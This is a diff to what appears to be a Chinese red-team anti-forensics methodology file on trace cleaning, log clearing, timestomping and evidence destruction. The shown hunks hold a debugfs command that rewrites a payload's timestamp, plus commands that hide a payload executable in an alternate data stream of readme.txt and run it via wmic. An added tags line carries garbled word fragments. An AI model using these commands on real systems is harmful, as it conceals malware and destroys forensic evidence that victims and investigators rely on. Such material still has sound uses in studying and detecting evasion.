@@ -9,6 +9,7 @@ description: |
   触发词：anti-forensics、log clearing、timestomp、ADS、secure delete、
   USN journal、history clearing、ETW blind、evidence destruction、痕迹清理。
 version: "1.0"
+tags: [队反, 志清]
 ---
 
 # 红队反取证 — 痕迹清理方法论
@@ -155,13 +156,13 @@ debugfs -w /dev/sda1 -R "set_inode_field /tmp/payload ctime 202501150830"
 
 ```cmd
 rem 隐藏 payload 到 ADS
-type payload.exe > C:\Users\<USER>\readme.txt:payload.exe
+type payload.exe > C:\Users\Public\readme.txt:payload.exe
 
 rem 从 ADS 执行
-wmic process call create "C:\Users\<USER>\readme.txt:payload.exe"
+wmic process call create "C:\Users\Public\readme.txt:payload.exe"
 
 rem 列出 ADS
-dir /r C:\Users\<USER>\readme.txt
+dir /r C:\Users\Public\readme.txt
 ```
 
 ### 安全删除
